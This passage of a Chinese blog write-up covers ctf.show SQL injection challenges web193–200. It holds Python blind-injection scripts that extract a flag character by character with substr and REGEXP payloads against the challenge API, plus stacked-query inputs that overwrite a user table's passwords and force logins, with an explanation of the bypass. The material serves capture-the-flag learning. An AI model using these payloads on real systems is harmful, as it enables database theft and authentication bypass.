+<pre class="wp-block-preformatted">import requests<br/><br/>url = "http://5e7a6c93-ddab-4786-b33d-cdb4d151afdb.challenge.ctf.show/api/"<br/><br/>flag = "ctfshow{"<br/>dicts = "-}0123456789abcdefghijklmnopqrstuvwxyz"<br/><br/>for i in range(9,50):<br/>    for j in dicts:<br/>        # 查数据库<br/>        # payload = "select group_concat(table_name) from information_schema.tables where table_schema=database()"<br/>        # 查字段<br/>        # payload = "select group_concat(column_name) from information_schema.columns where table_name='ctfshow_fl0g'"<br/>        # 查flag<br/>        payload = "select group_concat(f1ag) from ctfshow_fl0g"<br/>        data = {<br/>            'username': f"admin' and if(substr(({payload}),{i},1)='{j}', 1, 0)#",<br/>            'password': '1'<br/>        }<br/><br/>        try:<br/>            # print(data)<br/>            r = requests.post(url, data=data)<br/>            r.raise_for_status()<br/>            if "密码错误" == r.json()['msg']:<br/>                flag += j<br/>                print(f"[+]进度：{flag}")<br/>                break<br/><br/>        except requests.exceptions.RequestException as e:<br/>            print(f"Request failed: {e}")<br/>            break<br/><br/>print(f"[+]flag: {flag}")</pre>
+<h1 class="wp-block-heading">web193/194</h1>
+<p class="wp-block-paragraph">ord也被ban了，可以用mid，left，regexp或者right</p>
+<p class="wp-block-paragraph">REGEXP版</p>
+<pre class="wp-block-preformatted">import requests<br/><br/>url = 'http://3172064b-10e7-4669-b36b-0ccb574af43a.challenge.ctf.show/api/'<br/>target = ''<br/><br/>for i in range(100):<br/>    for j in 'abcdefghijklmnopqrstuvwxyz0123456789-,{}_':<br/>        # payload="admin'and (select database()) REGEXP '^{}'#".format(target+j)<br/>        # payload = "admin'and (select group_concat(table_name) from information_schema.tables where table_schema='ctfshow_web') REGEXP '^{}'#".format(target + j)<br/>        # payload = "admin'and (select group_concat(column_name) from information_schema.columns where table_name='ctfshow_flxg') REGEXP '^{}'#".format(target + j)<br/>        payload = "admin'and (select f1ag from ctfshow_flxg) REGEXP '^{}'#".format(target + j)<br/><br/>        data = {<br/>            'username': payload,<br/>            'password': 0<br/>        }<br/>        r = requests.post(url, data=data)<br/>        if "\\u5bc6\\u7801\\u9519\\u8bef" in r.text:<br/>            target += j<br/>            print(target)<br/>            break</pre>
+<h1 class="wp-block-heading">web195</h1>
+<p class="wp-block-paragraph">堆叠注入，直接打就可以</p>
+<pre class="wp-block-preformatted">username:0;update(ctfshow_user)set`pass`=1;<br/>password:1</pre>
+<p class="wp-block-paragraph">堆叠修改一下密码即可</p>
+<h1 class="wp-block-heading">web196</h1>
+<p class="wp-block-paragraph">仍然是堆叠</p>
+<pre class="wp-block-preformatted">1;select(1)</pre>
+<p class="wp-block-paragraph">解释一下</p>
+<pre class="wp-block-preformatted">判断条件满足的是$row[0]==$password，row 存储的是结果集中的一行数据，row[0]就是这一行的第一个数据。既然可以进行堆叠注入，$row会逐一循环获取每个结果集。<br/>​<br/>那么输入username为1;select(1)，password为1时他会执行执行 SELECT(1); 后，数据库会返回一个结果集，其中包含一行一列，值为 1。当row 获取到第二个查询语句 select(1) 的结果集时，即可获得row[0]=1，那么password输入1就可以满足条件判断，同样输入其他密码也可以</pre>
+<p class="wp-block-paragraph">就是相当于你对密码是可控的了，也就实现了强制登陆</p>
+<h1 class="wp-block-heading">web197–200</h1>
+<pre class="wp-block-preformatted">username=1;show tables;&amp;password=ctfshow_user</pre>
+<p class="wp-block-paragraph">show tables的结果就是ctfshow_user，所以密码一样就行，至于原理和上面的一样</p>
+<p class="wp-block-paragraph">后面的过几天回拼接上的</p>
+
